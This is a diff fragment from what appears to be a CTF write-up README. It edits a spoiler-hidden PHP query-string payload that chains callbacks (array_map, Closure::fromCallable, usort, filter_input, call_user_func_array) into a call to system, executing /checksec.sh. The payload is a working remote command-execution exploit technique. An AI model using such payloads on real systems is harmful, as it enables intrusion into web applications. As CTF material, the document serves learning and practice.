@@ -21,7 +21,7 @@ Despite the players play CTFs happily sometimes, sometimes CTFs play the players
 <details><summary>Spoiler alert</summary>
 
 ```
-?🍇[0]=array_map&🍇[1][0]=Closure&🍇[1][1]=fromCallable&🍇[2]=call_user_func&🍇[3][0][1]=10&🍇[3][options]=system&🍇[4]=usort&🍇[5]=\filter_input&🍇[6]=call_user_func_array&%5cfilter_input=/checksec.sh
+?🍇[0]=array_map&🍇[1][0]=Closure&🍇[1][1]=fromCallable&🍇[2]=call_user_func&🍇[3][0][1]=10&🍇[3][options]=system&🍇[4]=usort&🍇[5]=\filter_input&🍇[6]=call_user_func_array&\filter_input=/checksec.sh
 ```
 
 * WTF? Explain later...
